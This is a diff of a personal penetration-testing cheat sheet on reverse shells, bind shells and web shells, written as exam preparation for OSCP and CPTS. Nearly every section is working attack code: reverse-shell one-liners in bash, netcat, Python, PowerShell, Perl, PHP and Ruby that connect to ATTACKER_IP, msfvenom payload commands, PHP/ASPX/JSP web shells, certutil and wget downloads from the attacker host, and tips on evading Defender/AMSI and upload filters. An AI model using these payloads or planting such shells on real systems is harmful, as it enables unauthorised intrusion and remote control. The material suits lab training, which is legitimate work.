@@ -1,195 +1,305 @@
-# Shells - Reverse Shells, Bind Shells, Webshells
+# Shells — Reverse Shells, Bind Shells, Web Shells
 
-## Concepts
+Related: [[post_exploitation]] (stabilising in depth) · [[metasploit_msfvenom]] (generating payloads) · [[file_transfers]]
 
-### Reverse Shell vs Bind Shell
+> **📚 Sources to keep open**
+> 
+> - InternalAllTheThings — [Reverse Shell Cheatsheet](https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/) — one-liners for nearly every language and tool (awk, Lua, Go, Java, Groovy, socat, OpenSSL…), plus TTY-spawn tricks. Use it when the target lacks bash, nc and Python.
+> - [revshells.com](https://www.revshells.com/) — fills your IP/port into the same kind of one-liners, with encoding options.
 
-|Type|Who connects|When to use|
-|---|---|---|
-|**Reverse shell**|Target connects back to you|Most common — works through NAT and most firewalls|
-|**Bind shell**|You connect to the target|Use when the target can't initiate outbound connections|
+## Contents
 
-### Staged vs Stageless
-
-|Type|How it works|Catch with|
-|---|---|---|
-|**Stageless**|Full payload in one file — connects and gives shell immediately|`nc -lvnp <port>` or `multi/handler`|
-|**Staged**|Small stager connects first, downloads full payload from your listener|`multi/handler` only — netcat won't work|
-
-See [[11-CHEATSHEETS/msfvenom]] for generating payloads with msfvenom.
+- [[#Before You Fire Anything|Before You Fire Anything]] (the 90%-of-failures checklist)
+- [[#Concepts|Concepts]] — [[#Reverse vs Bind|reverse vs bind]] · [[#Staged vs Stageless (msfvenom payloads)|staged vs stageless]] · [[#Cert scope — OSCP vs CPTS|cert scope]]
+- [[#Listeners|Listeners]]
+- [[#Reverse Shell One-Liners|Reverse Shell One-Liners]] — [[#Bash|bash]] · [[#Netcat|nc]] · [[#Python|python]] · [[#PowerShell (Windows)|powershell]] · [[#Perl / PHP / Ruby|perl/php/ruby]]
+- [[#msfvenom — Quick Payloads|msfvenom — Quick Payloads]]
+- [[#Writing a Payload File Cleanly (no quoting hell)|Writing a Payload File Cleanly]]
+- [[#Web Shells|Web Shells]] — [[#PHP|PHP]] · [[#ASPX (IIS / .NET)|ASPX]] · [[#JSP (Tomcat / Java)|JSP]] · [[#Upgrading a Web Shell to a Reverse Shell|upgrade to revshell]]
+- [[#Shell Stabilisation — Quick Reference|Shell Stabilisation]]
+- [[#Troubleshooting|Troubleshooting]]
+- [[#Exam Tips (CPTS / OSCP)|Exam Tips]]
 
 ---
 
-## Setting Up a Listener
+## Before You Fire Anything
 
-Always start your listener **before** triggering the payload.
+Four things cause almost every "it won't connect / returns 0 / nothing lands":
 
 ```bash
-# Netcat — works for stageless shells
-nc -lvnp 4444
-
-# Metasploit multi/handler — required for staged payloads and Meterpreter
-msfconsole -q
-use exploit/multi/handler
-set PAYLOAD <match your payload exactly>
-set LHOST <your IP>
-set LPORT 4444
-run -j        # -j = background job, keeps console free
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+ip addr show tun0        # 1. YOUR IP = the VPN tun0 address (10.10.x.x / 10.x on HTB/THM)
+nc -lvnp 4444            # 2. LISTENER FIRST, every time — before you trigger anything
 ```
 
-> Ports below 1024 require `sudo`. Use 4444, 9001, 1234 etc. to avoid this. If a port is blocked, try 80, 443, or 8080 — often allowed through firewalls.
+1. **Right interpreter.** Check what exists before choosing a one-liner:
+    
+    ```bash
+    # ── TARGET MACHINE ──
+    which bash sh nc ncat python3 python perl php ruby socat 2>/dev/null
+    ```
+    
+
+> **In a file → `<?php … ?>`. On the command line → `php -r '…'` / `bash -c '…'`.** Pasting the CLI form (`php -r '...'`) into an uploaded file just prints it — the server needs the `<?php ?>` tags to execute. This cuts both ways for every language.
+
+---
+
+## Concepts
+
+### Reverse vs Bind
+
+|Type|Who connects|When to use|
+|---|---|---|
+|**Reverse shell**|Target connects back to you|Default — works through NAT and most firewalls (outbound is rarely blocked)|
+|**Bind shell**|You connect to the target|Target can't make outbound connections, but you can reach a port on it|
+|**Web shell**|You send commands over HTTP|You can write a file the web server executes; good stepping stone to a reverse shell|
+
+### Staged vs Stageless (msfvenom payloads)
+
+|Type|How it works|Catch with|
+|---|---|---|
+|**Stageless** (`shell_reverse_tcp`)|Whole payload in one file|`nc -lvnp <port>` or `multi/handler`|
+|**Staged** (`shell/reverse_tcp`)|Small stager fetches the rest from your listener|`multi/handler` only — netcat can't serve the stage|
+
+> **Spot the difference by the slash:** `windows/x64/shell_reverse_tcp` (underscore) = stageless; `windows/x64/shell/reverse_tcp` (slash) = staged. Prefer **stageless + netcat** — it keeps you off Metasploit (⚠️ OSCP: one-use limit).
+
+### Cert scope — OSCP vs CPTS
+
+||OSCP|CPTS|
+|---|---|---|
+|**Metasploit / Meterpreter**|**One machine only** in the exam — spend it wisely; do everything else with manual shells (nc/socat/one-liners)|No such limit — use it freely, but know the manual route anyway|
+|**msfvenom**|Allowed and unlimited (it's not "using Metasploit to exploit") — generate stageless payloads, catch with `nc`|Allowed|
+|**Auto-exploit scanners**|No Nessus/OpenVAS/sqlmap `--os-shell` auto-chains|Fewer restrictions, but document every step|
+|**Emphasis**|Manual, repeatable, screenshot each step for the report|Chaining, pivoting, AD — shells often ride through a SOCKS proxy (see [[pivoting]])|
+
+> Through a **pivot / SOCKS proxy** (common on CPTS) a reverse shell back to your box may not route — the target can't reach your `tun0`. Either catch it on the pivot host, or use a **bind shell** and connect through the proxy with `proxychains`.
+
+---
+
+## Listeners
+
+Always start the listener **before** triggering the payload.
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+nc -lvnp 4444                 # stageless shells
+rlwrap nc -lvnp 4444          # + arrow keys/history (great for Windows shells)
+pwncat-cs -lp 4444            # Linux: auto-upgrades to a full TTY
+
+# Metasploit multi/handler — staged payloads / Meterpreter
+msfconsole -q -x "use exploit/multi/handler; set PAYLOAD <exact payload>; set LHOST tun0; set LPORT 4444; run -j"
+```
+
+> Ports below 1024 need `sudo`. If 4444 never connects, try **80 / 443 / 8080** — egress filtering usually allows web ports.
 
 ---
 
 ## Reverse Shell One-Liners
 
-Replace `ATTACKER_IP` and `PORT` throughout. Try multiple if the first fails — tool availability varies by system.
+Replace `ATTACKER_IP` (your **tun0** IP) and `4444`. If one fails, try the next — what's installed varies. Quick check: `which bash nc ncat python3 python perl php ruby socat`.
 
 ### Bash
 
 ```bash
 bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1
 
-# Alternative (useful if above is blocked)
+# Wrapped — use this whenever the command is run by `sh`, cron, a web app, or anything not bash:
 bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1'
-
-# Via /dev/tcp — requires bash compiled with --enable-net-redirections
-# Not available on minimal installs (Alpine, busybox)
 ```
+
+> `/dev/tcp` is a **bash** feature. On Debian/Ubuntu `/bin/sh` is **dash**, which doesn't have it — so the bare version fails whenever something else runs your command through `sh` (PHP `system()`, cron, most web apps). The `bash -c '…'` wrapper fixes that. **When in doubt, always wrap.**
 
 ### Netcat
 
 ```bash
-# With -e flag (traditional netcat / ncat)
+# With -e (ncat / traditional netcat)
 nc -e /bin/bash ATTACKER_IP 4444
-nc -e /bin/sh ATTACKER_IP 4444
 
-# Without -e flag (OpenBSD netcat — most modern Linux distros)
-# Uses a named pipe (FIFO) to create circular data flow
-mkfifo /tmp/f; nc ATTACKER_IP 4444 < /tmp/f | /bin/sh > /tmp/f 2>&1; rm /tmp/f
+# Without -e (OpenBSD netcat — most modern distros) — a named pipe stands in for -e
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc ATTACKER_IP 4444 > /tmp/f
 
-# Bind shell (no -e flag) — listens on target, you connect to it
-mkfifo /tmp/f; nc -lvnp 8080 < /tmp/f | /bin/sh > /tmp/f 2>&1; rm /tmp/f
-# Then from attacker: nc <target_ip> 8080
+# Bind shell (target listens, you connect with: nc <target_ip> 8080)
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc -lvnp 8080 > /tmp/f
 ```
 
-> Most modern Linux distros ship OpenBSD netcat which removes `-e` for security reasons. The named pipe method recreates the same functionality. Both commands clean up `/tmp/f` when the connection closes.
+> **How the mkfifo shell works:** `/tmp/f` is a pipe. Whatever arrives from your nc is written into it, `cat` feeds it to `/bin/sh`, and the shell's output goes back out through nc — a loop that recreates `-e`. **`nc -e` is stripped from most modern netcat**, so this is usually the one you need; `nc -h` tells you which variant you have.
 
 ### Python
 
 ```bash
-# Python 3
 python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("ATTACKER_IP",4444));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("/bin/bash")'
-
-# Python 2
-python -c 'import socket,os,pty;s=socket.socket();s.connect(("ATTACKER_IP",4444));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("/bin/bash")'
-
-# Check which is available
-which python3 python 2>/dev/null
+# Python 2: same with `python`
 ```
+
+> Prefer this when Python's present — it spawns a **PTY**, so the shell is half-stabilised from the start.
 
 ### PowerShell (Windows)
 
 ```powershell
-# Full interactive PowerShell reverse shell
-powershell -c "$client = New-Object System.Net.Sockets.TCPClient('ATTACKER_IP',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
-
-# Shorter — basic cmd shell
-powershell -nop -c "$c=New-Object Net.Sockets.TCPClient('ATTACKER_IP',4444);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$s.Write([Text.Encoding]::ASCII.GetBytes($r),0,$r.Length)}"
+powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('ATTACKER_IP',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
 
-### Perl
+> **Defender/AMSI often blocks this exact string.** Alternatives: upload `nc.exe` and run `nc.exe ATTACKER_IP 4444 -e cmd`, or use an msfvenom `shell_reverse_tcp` `.exe`. For passing it through a web shell, base64-encode it for `-EncodedCommand` (UTF-16LE): `echo -n '<ps one-liner>' | iconv -t UTF-16LE | base64 -w0` → `powershell -enc <b64>`.
+
+### Windows — nc.exe
+
+```powershell
+C:\Windows\Temp\nc.exe ATTACKER_IP 4444 -e cmd.exe
+```
+
+### Perl / PHP / Ruby
 
 ```bash
 perl -e 'use Socket;$i="ATTACKER_IP";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'
-```
-
-### Ruby
-
-```bash
+php -r '$sock=fsockopen("ATTACKER_IP",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
 ruby -rsocket -e 'exit if fork;c=TCPSocket.new("ATTACKER_IP","4444");while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'
 ```
 
-### PHP (command line)
-
-```bash
-php -r '$sock=fsockopen("ATTACKER_IP",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
-```
+> **The PHP `<&3 >&3 2>&3` one-liner is the flaky one** — it assumes the socket is file descriptor 3. If it connects then dies instantly (looks like "returns 0"), the fd isn't 3. Fixes, in order: (1) you already have a webshell → **don't use this at all**, fire the bash payload through `?cmd=` instead (see [[#Upgrading a Web Shell to a Reverse Shell]]); (2) use the proc_open form: `php -r '$s=fsockopen("ATTACKER_IP",4444);$p=proc_open("/bin/sh -i",array(0=>$s,1=>$s,2=>$s),$pipes);'`; (3) try fd 4 or 5. Remember: this is the **CLI** form — in an uploaded file it must be `<?php … ?>`.
 
 ### Choosing the Right One
 
 |Situation|Use|
 |---|---|
-|Linux, bash available|`bash -i >& /dev/tcp/...`|
-|Linux, no -e netcat|mkfifo + netcat|
-|Python on target|Python one-liner — spawns PTY, more stable|
-|Windows target|PowerShell|
-|Scripting language injection (web app)|Python or Perl — no binary needed|
-|Full Meterpreter session wanted|msfvenom payload + multi/handler|
+|Linux, bash present|`bash -c 'bash -i >& /dev/tcp/…'`|
+|Linux, nc without `-e`|mkfifo + nc|
+|Python on target|Python one-liner (spawns a PTY — more stable)|
+|Already have a webshell / RCE|bash payload through `?cmd=` with `--data-urlencode` (not a PHP revshell file)|
+|Windows|`nc.exe -e cmd` → PowerShell one-liner → msfvenom exe|
+|Lots of options|[revshells.com](https://www.revshells.com/) generates all of these for your IP/port|
 
 ---
 
-## Webshells
+## msfvenom — Quick Payloads
 
-A webshell is a server-side script that accepts commands via HTTP and executes them on the server. Useful when firewalls block reverse shells but allow HTTP/HTTPS traffic.
-
-**Workflow:** upload script → trigger via URL → execute commands → upgrade to full reverse shell
-
-### Pre-built Webshells on Kali (check the)
+When a one-liner won't fit (no interpreter, you need a binary/ASPX/WAR, or an upload wants a real file). All **stageless** so plain `nc -lvnp 4444` catches them — this is msfvenom, **not** "using Metasploit to exploit", so it's fine for OSCP. `LHOST` accepts the literal interface name `tun0`.
 
 ```bash
-ls /usr/share/webshells/
-ls /usr/share/webshells/php/
-
-# PentestMonkey PHP reverse shell — edit LHOST and LPORT, then upload
-cp /usr/share/webshells/php/php-reverse-shell.php .
-nano php-reverse-shell.php    # change $ip and $port at the top
-```
-
-### PHP Webshell (minimal)
-
-```php
-<?php echo shell_exec($_GET["cmd"]); ?>
+# ── ATTACKER MACHINE ── (LHOST = your tun0 IP, or literally tun0)
+# Linux ELF
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=tun0 LPORT=4444 -f elf -o shell.elf
+# Windows EXE
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=tun0 LPORT=4444 -f exe -o shell.exe
+# ASPX (IIS)
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=tun0 LPORT=4444 -f aspx -o shell.aspx
+# WAR (Tomcat manager upload)
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=tun0 LPORT=4444 -f war -o shell.war
+# PHP (raw; prepend "<?php " if the file isn't already wrapped)
+msfvenom -p php/reverse_php LHOST=tun0 LPORT=4444 -f raw -o shell.php
 ```
 
 ```bash
-# Usage
-curl "http://<target>/uploads/shell.php?cmd=id"
-curl "http://<target>/uploads/shell.php?cmd=whoami"
+# ── Catch it ──
+nc -lvnp 4444                 # stageless (the payloads above)
+# staged payload instead (shell/reverse_tcp)? → multi/handler only
 ```
 
-### PHP Webshell (with output formatting)
+> **32-bit target?** Swap `x64` → `x86` (or drop the arch). A 64-bit payload won't run on a 32-bit host.
 
-```php
-<?php echo "<pre>" . shell_exec($_GET["cmd"]) . "</pre>"; ?>
+---
+
+## Writing a Payload File Cleanly (no quoting hell)
+
+Reverse-shell files are full of `"`, `'` and `>&`, which wreck `echo`. Don't fight it:
+
+```bash
+# ── best: heredoc with a QUOTED terminator (everything literal, no expansion) ──
+cat > shell.phtml <<'EOF'
+<?php exec("/bin/bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1'"); ?>
+EOF
+
+# ── or skip quoting entirely ──
+nano shell.phtml        # paste, Ctrl+O, Enter, Ctrl+X
+
+# ── verify before uploading ──
+cat shell.phtml         # must start <?php and end ?>, quotes intact
 ```
 
-### PHP Webshell (POST-based — avoids GET logging)
+> `<<'EOF'` (quoted) = literal; `<<EOF` (unquoted) would try to expand `$` and backticks and mangle the payload. The interactive heredoc shows a `>` continuation prompt per line — that's bash waiting, not something you type.
+
+---
+
+## Web Shells
+
+A web shell is a server-side script that runs commands sent over HTTP. Use it when you can **write a file the web server will execute** — through a file upload, or because you already have command execution and want something persistent.
+
+**Workflow:** get a script into the webroot → request it with a command → upgrade to a reverse shell.
+
+### Writing a Shell to the Webroot (from blind RCE)
+
+If an exploit gives you **command execution without output** (or a clunky one-shot), write a web shell into the webroot so you can run commands — and see their output — through the browser.
+
+**Step 1 — find the webroot.** Defaults:
+
+|Web server|Default webroot|
+|---|---|
+|Apache (Debian/Ubuntu)|`/var/www/html/`|
+|Nginx (Debian/Ubuntu package)|`/var/www/html/`|
+|Nginx (RHEL/CentOS package)|`/usr/share/nginx/html/`|
+|Nginx (compiled from source)|`/usr/local/nginx/html/`|
+|IIS|`C:\inetpub\wwwroot\`|
+|XAMPP|`C:\xampp\htdocs\` (Linux: `/opt/lampp/htdocs/`)|
+
+Defaults are only a starting guess — the real one is in the server config:
+
+```bash
+# ── TARGET MACHINE (via your RCE) ─────────────────────────────
+grep -ri "DocumentRoot" /etc/apache2/ /etc/httpd/ 2>/dev/null
+grep -ri "root " /etc/nginx/sites-enabled/ /etc/nginx/nginx.conf 2>/dev/null
+```
+
+**Step 2 — write the shell.** Match the language the server runs (PHP on Apache/Nginx, ASPX on IIS).
+
+```bash
+# ── TARGET MACHINE (Linux, via your RCE) ──────────────────────
+echo '<?php system($_REQUEST["cmd"]); ?>' > /var/www/html/shell.php
+```
+
+```powershell
+# ── TARGET MACHINE (Windows/IIS, via your RCE) — download an ASPX shell into the webroot
+certutil -urlcache -split -f http://ATTACKER_IP:8000/shell.aspx C:\inetpub\wwwroot\shell.aspx
+```
+
+**Step 3 — use it.**
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+curl "http://TARGET_IP/shell.php?cmd=id"
+```
+
+> **Can't write there?** The web server user (`www-data`, `apache`, `IIS APPPOOL\…`) may not own the webroot. Try a writable subfolder (`uploads/`, `images/`, `cache/`) — find one with `find /var/www -writable -type d 2>/dev/null`.
+
+### Pre-built Web Shells on Kali
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+ls /usr/share/webshells/            # php, asp, aspx, jsp, perl…
+cp /usr/share/webshells/php/php-reverse-shell.php .     # PentestMonkey — edit $ip and $port
+```
+
+> PentestMonkey's `php-reverse-shell.php` uses `proc_open` with proper stream handling — far more reliable than the fd-3 `exec("/bin/sh -i <&3…")` one-liner. Rename to a bypass extension (`.phtml`/`.php5`) if the upload filter blocks `.php`.
+
+### PHP
 
 ```php
-<?php
-if ($_POST['cmd']) {
-    echo "<pre>" . shell_exec($_POST['cmd']) . "</pre>";
-}
-?>
+<?php system($_REQUEST["cmd"]); ?>
+```
+
+`$_REQUEST` accepts the parameter from GET **or** POST. Wrap the output in `<pre>` for readable formatting in a browser:
+
+```php
+<?php echo "<pre>" . shell_exec($_REQUEST["cmd"]) . "</pre>"; ?>
 ```
 
 ```bash
-curl -X POST -d "cmd=id" http://<target>/uploads/shell.php
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+curl "http://TARGET_IP/uploads/shell.php?cmd=id"
+curl -X POST -d "cmd=id" http://TARGET_IP/uploads/shell.php    # POST keeps the command out of access logs
 ```
 
-### PHP Webshell with Password Protection
+> **On a real engagement**, add a check so only you can use it (e.g. require a secret parameter), and delete it afterwards — an open web shell left behind is a vulnerability you created. Note it in your report.
 
-```php
-<?php
-$password = "yourpassword";
-if ($_POST['auth'] === $password && $_POST['cmd']) {
-    echo "<pre>" . shell_exec($_POST['cmd']) . "</pre>";
-}
-?>
-```
-
-### ASPX Webshell (Windows IIS / .NET)
+### ASPX (IIS / .NET)
 
 ```aspx
 <%@ Page Language="C#" %>
@@ -207,7 +317,7 @@ if (Request["cmd"] != null) {
 %>
 ```
 
-### JSP Webshell (Tomcat / Java servers)
+### JSP (Tomcat / Java)
 
 ```jsp
 <%@ page import="java.io.*" %>
@@ -215,130 +325,88 @@ if (Request["cmd"] != null) {
 String cmd = request.getParameter("cmd");
 if (cmd != null) {
     Process p = Runtime.getRuntime().exec(new String[]{"/bin/sh", "-c", cmd});
-    BufferedReader reader = new BufferedReader(new InputStreamReader(p.getInputStream()));
-    String line;
-    out.println("<pre>");
-    while ((line = reader.readLine()) != null) { out.println(line); }
+    BufferedReader r = new BufferedReader(new InputStreamReader(p.getInputStream()));
+    String line; out.println("<pre>");
+    while ((line = r.readLine()) != null) { out.println(line); }
     out.println("</pre>");
 }
 %>
 ```
 
+> On Tomcat, JSP shells are usually deployed as a `.war` through the manager app (`msfvenom -f war`, or zip the JSP into a war).
 
-### Upgrading a Webshell to a Full Reverse Shell
+### Upgrading a Web Shell to a Reverse Shell
 
-Webshells are limited — one command at a time, no interactivity. Upgrade to a proper shell as soon as possible.
+Web shells are one-command-at-a-time and leave obvious log entries. Use them to launch a real shell, then work there. **This is the move once `?cmd=id` works — don't bother uploading a PHP reverse-shell file.**
 
 ```bash
-# Start listener first
+# ── ATTACKER MACHINE ──────────────────────────────────────────
 nc -lvnp 4444
 
-# Then trigger via webshell URL — Linux target:
-curl "http://<target>/shell.php?cmd=bash+-c+'bash+-i+>%26+/dev/tcp/ATTACKER_IP/4444+0>%261'"
-
-# Or use curl which handles encoding:
-curl "http://<target>/shell.php?cmd=bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1'"
-
-# Windows target — trigger PowerShell reverse shell via webshell:
-# URL-encode the PowerShell one-liner and pass as cmd parameter
-# Easiest: use Burp to send the request with the raw PowerShell in the body
+# Let curl URL-encode the payload for you (-G puts --data-urlencode into the query string)
+curl -G "http://TARGET_IP/shell.php" --data-urlencode "cmd=bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1'"
 ```
+
+> **Why encoding matters:** spaces, `&`, `>` and `|` all have meaning in a URL. Pasting the raw payload into a browser or a plain `curl "…?cmd=…"` breaks it. `--data-urlencode` (or Burp's encoder) handles it for you. No leading `;` is needed here — a webshell runs your string directly, with no prior command to break out of.
 
 ---
 
-## Shell Stabilisation
+## Shell Stabilisation — Quick Reference
 
-Raw shells are fragile — Ctrl+C kills them, no tab complete, no arrow keys. Stabilise immediately.
-
-### Method 1 — Python PTY (most common)
+The full walkthrough (and why each step matters) is in [[post_exploitation]] §1. **Do this before `sudo -l` / `su`** — they need a real TTY, and "Authentication failure" with a correct password usually means you skipped it.
 
 ```bash
-# On target
-python3 -c 'import pty; pty.spawn("/bin/bash")'
-# or: python -c 'import pty; pty.spawn("/bin/bash")'
-
-# Background it
-Ctrl+Z
-
-# Fix your terminal
-stty raw -echo; fg
-
-# Set terminal type and size (run 'stty size' locally to get your dimensions)
-export TERM=xterm
-stty rows 38 columns 116
+# TARGET:     python3 -c 'import pty; pty.spawn("/bin/bash")'
+# TARGET:     Ctrl+Z
+# ATTACKER:   stty raw -echo; fg
+# TARGET:     export TERM=xterm; stty rows <r> columns <c>      # get r/c from `stty size` on your box
 ```
 
-### Method 2 — script
+**socat — fully stable TTY** (needs socat on the target — transfer a static binary if missing):
 
 ```bash
-script /dev/null -c bash
-# Then: Ctrl+Z → stty raw -echo; fg → export TERM=xterm
-```
-
-### Method 3 — socat (fully stable, best option)
-
-```bash
-# Attacker — start listener
+# ── ATTACKER MACHINE ──
 socat file:`tty`,raw,echo=0 tcp-listen:4444
-
-# Target — connect back (needs socat installed or transferred)
+# ── TARGET MACHINE ──
 socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:4444
 ```
 
-Transfer socat if not on target:
+**Windows:** `rlwrap nc -lvnp 4444` on your side; ConPtyShell for a true interactive console.
 
-```bash
-# Attacker — serve it
-python3 -m http.server 80
-
-# Target — download and run
-wget http://ATTACKER_IP/socat -O /tmp/socat; chmod +x /tmp/socat
-/tmp/socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:4444
-```
-
-### Method 4 — rlwrap (Windows shells)
-
-Windows shells don't have Python PTY. Use `rlwrap` on your listener for arrow keys and history:
-
-```bash
-# Attacker — wrap netcat with rlwrap
-rlwrap nc -lvnp 4444
-```
-
-### Upgrade Shell → Meterpreter
-
-If you have a basic shell and want full Meterpreter capabilities:
-
-```bash
-# In msfconsole
-use post/multi/manage/shell_to_meterpreter
-set SESSION <id>
-run
-```
+**Shell → Meterpreter** (⚠️ OSCP: one-use Metasploit): `use post/multi/manage/shell_to_meterpreter` → `set SESSION <id>` → `run`.
 
 ---
 
-## Payload Selection Strategy
+## Troubleshooting
 
-|Factor|Consideration|
-|---|---|
-|**Target OS**|Windows → PowerShell. Linux → bash, Python, netcat|
-|**Available tools**|Check with `which python3 nc perl ruby php`|
-|**Network restrictions**|Try ports 80, 443, 8080 if 4444 is blocked|
-|**Execution context**|Web shell → use webshell payloads. SSH/RCE → direct one-liners|
-|**Need Meterpreter**|Generate with msfvenom, catch with multi/handler|
+|Symptom|Likely cause|Fix|
+|---|---|---|
+|Listener shows nothing at all|Payload aimed at the wrong IP (target's subnet / your `eth0`)|`ip addr show tun0` → use that IP|
+|Connects then dies instantly / "returns 0"|`sh` ran a bash-only `/dev/tcp` payload, **or** PHP fd-3 socket wasn't 3|Wrap: `bash -c '…'`; for PHP use the `proc_open` form or a webshell pivot|
+|`bash: /dev/tcp/…: No such file`|`/bin/sh` is dash, not bash|`bash -c 'bash -i >& /dev/tcp/…'`|
+|Payload through `?cmd=` does nothing / partial|URL not encoded (`&`,space,`>&` eaten)|`curl -G … --data-urlencode "cmd=…"`|
+|Uploaded file prints as text instead of running|CLI form in a file, or wrong extension|File needs `<?php … ?>`; use `.phtml`/`.php5` if `.php` blocked|
+|`nc -e` → `invalid option -- 'e'`|OpenBSD netcat (no `-e`)|mkfifo + nc one-liner|
+|Nothing connects on 4444, other ports fine|Egress filtering|Listen on **443 / 80 / 8080**|
+|Shell is dumb (no tab, Ctrl-C kills it)|Not a real TTY yet|Stabilise (section above)|
+|`sudo -l`/`su` says auth failure with right password|No TTY|Stabilise first|
+|Windows one-liner silently fails|Defender/AMSI blocked it|`nc.exe -e cmd`, msfvenom `.exe`, or `-EncodedCommand`|
+|Reverse shell won't route (pivot/CPTS)|Target can't reach your `tun0` through the proxy|Bind shell + `proxychains`, or catch on the pivot host|
 
 ---
 
-## eJPT Tips
+## Exam Tips (CPTS / OSCP)
 
-- **Try bash first** — it's on almost every Linux system and the one-liner is simple.
-- **If bash fails, try Python** — the Python payload spawns a PTY directly so it's more stable than raw bash.
-- **OpenBSD netcat doesn't have `-e`** — use the mkfifo method instead. `nc --help` will tell you which variant is installed.
-- **Port 4444 is obvious** — if nothing connects, try 80 or 443. Web traffic is almost never blocked outbound.
-- **Stabilise before doing anything else** — a raw shell that dies when you press Ctrl+C is a liability. 30 seconds to stabilise saves hours of reconnecting.
-- **Webshells → full shells immediately** — webshells are one-command-at-a-time and fragile. Use them to trigger a reverse shell, then work in the proper shell.
-- **`/usr/share/webshells/`** — check here before writing your own. PentestMonkey's PHP reverse shell is the standard, just edit the IP and port.
-- **URL-encode when passing payloads through webshells** — spaces, `&`, `>`, `|` all break HTTP parameters. Use Burp or curl which handles encoding, rather than pasting raw into a browser URL.
-- **Keep a listener open** — start `nc -lvnp 4444` or `multi/handler` before triggering anything. If you trigger first, the connection drops before anything is listening.
-- **PayloadsAllTheThings** — bookmark `https://github.com/swisskyrepo/PayloadsAllTheThings` for unusual platforms (Android, Java, Groovy, Lua, etc.)
+- **Your IP is `tun0`** — not the target's subnet, not `eth0`. The single most common reason a shell never lands.
+- **Listener first, every time.**
+- **`bash -c '…'` wrapper by default** — the bare `/dev/tcp` one-liner dies whenever `sh` (dash) runs it.
+- **OpenBSD nc has no `-e`** — use mkfifo. `nc -h` tells you which variant you have.
+- **Already have a webshell? Pivot straight to a reverse shell** through `?cmd=` with `--data-urlencode` — don't fiddle with PHP reverse-shell files.
+- **In a file `<?php ?>`, on the CLI `php -r`** — never paste one into the other.
+- **Port 4444 blocked? Try 443 / 80.**
+- **Find the real webroot in the server config** before writing a shell — defaults vary by distro and install method.
+- **Stageless + netcat (and msfvenom is fine)** keeps your one Metasploit use for when you truly need it (OSCP).
+- **Stabilise before `sudo -l`/`su`** — they need a real TTY.
+- **CPTS pivots:** a reverse shell may not route back through a SOCKS proxy — think bind shell + `proxychains`, or catch on the pivot.
+- **Track every shell/file you drop** — remove them at the end and list them in the report.
+- **Target has an unusual interpreter?** Search the InternalAllTheThings reverse shell cheatsheet for it before giving up.
